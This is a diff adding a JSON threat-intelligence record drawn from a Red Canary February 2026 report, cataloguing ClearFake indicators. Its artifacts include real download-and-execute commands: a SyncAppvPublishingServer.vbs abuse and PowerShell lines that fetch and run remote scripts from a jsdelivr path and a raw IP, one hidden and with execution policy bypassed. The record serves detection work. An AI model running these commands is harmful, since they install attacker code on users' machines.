@@ -1,0 +1,43 @@
+{
+ "id": "2026-02-19-red-canary-intelligence-insights-february-2026",
+ "source": "red-canary",
+ "sourceName": "Red Canary",
+ "title": "Intelligence Insights: February 2026",
+ "url": "https://redcanary.com/blog/threat-intelligence/intelligence-insights-february-2026/",
+ "published": "2026-02-19",
+ "summary": "RMMs reign supreme, ClearFake and PS1Bot debut in this month’s edition of Intelligence Insights",
+ "techniques": [
+  "T1204.004"
+ ],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "'C:\\WINDOWS\\System32\\WScript.exe' 'C:\\WINDOWS\\system32\\SyncAppvPublishingServer.vbs' 'n;&(gal i*x)(&(gcm *stM*) 'cdn.jsdelivr.net/gh/grading-chatter-dock73/vigilant-bucket-gui/p1lot')'",
+   "program": "wscript.exe",
+   "section": "Clearly corrupt: ClearFake"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\WindowsPowerShell\\v1.0\\PowerShell.exe",
+   "section": "Clearly corrupt: ClearFake"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "'C:\\Windows\\system32\\WindowsPowerShell\\v1.0\\PowerShell.exe' -c iex(irm 158.94.209.33 -UseBasicParsing)",
+   "program": "powershell.exe",
+   "section": "Clearly corrupt: ClearFake"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "'C:\\Windows\\system32\\WindowsPowerShell\\v1.0\\PowerShell.exe' -w h -c '$w=New-Object -ComObject WinHttp.WinHttpRequest.5.1;$w.Open('GET','https://cdn.jsdelivr.net/gh/www1day7/msdn/fase32',0);$w.Send();$f=$env:TEMP+'\\FVL.ps1';$w.ResponseText>$f;powershell -w h -ep bypass -f $f'",
+   "program": "powershell.exe",
+   "section": "Clearly corrupt: ClearFake"
+  }
+ ]
+}
